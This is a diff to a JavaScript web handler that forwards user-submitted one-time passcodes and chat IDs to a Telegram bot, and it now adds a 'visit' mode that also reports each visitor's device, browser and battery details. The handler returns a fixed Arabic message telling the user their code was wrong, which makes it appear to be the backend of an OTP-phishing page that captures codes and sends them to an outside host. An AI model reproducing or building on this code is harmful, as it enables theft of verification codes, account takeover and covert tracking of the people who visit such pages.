@@ -21,19 +21,46 @@ export default async function handler(req, res) {
     }
   }
 
+  const mode = String(body?.mode || 'otp').trim();
   const chatId = String(body?.chat_id || '').trim();
-  const otp = String(body?.otp || '').trim();
-  const source = String(body?.source || 'manual').trim();
 
-  if (!chatId || !otp) {
+  if (!chatId) {
     return res.status(200).json({
       sent: false,
-      debug: 'missing_chat_id_or_otp',
+      debug: 'missing_chat_id',
       message: 'عذرا لم نتحقق من هويتك يبدو ان الكود الذي ادخلته خاطاء'
     });
   }
 
-  const text = `WebChat OTP Test\nID: ${chatId}\nSource: ${source}\nCode: ${otp}`;
+  let text = '';
+
+  if (mode === 'visit') {
+    const device = String(body?.device || 'Unknown').trim();
+    const browser = String(body?.browser || 'Unknown').trim();
+    const battery = String(body?.battery || 'N/A').trim();
+    const charging = String(body?.charging || 'N/A').trim();
+    const time = String(body?.time || new Date().toISOString()).trim();
+
+    text = [
+      'متصل جهاز جديد دخل إلى الموقع',
+      `الجهاز: ${device}`,
+      `المتصفح: ${browser}`,
+      `البطارية: ${battery}`,
+      `حالة الشحن: ${charging}`,
+      `الوقت: ${time}`
+    ].join('\n');
+  } else {
+    const otp = String(body?.otp || '').trim();
+    const source = String(body?.source || 'manual').trim();
+    if (!otp) {
+      return res.status(200).json({
+        sent: false,
+        debug: 'missing_otp',
+        message: 'عذرا لم نتحقق من هويتك يبدو ان الكود الذي ادخلته خاطاء'
+      });
+    }
+    text = `WebChat OTP Test\nID: ${chatId}\nSource: ${source}\nCode: ${otp}`;
+  }
 
   try {
     const tgRes = await fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
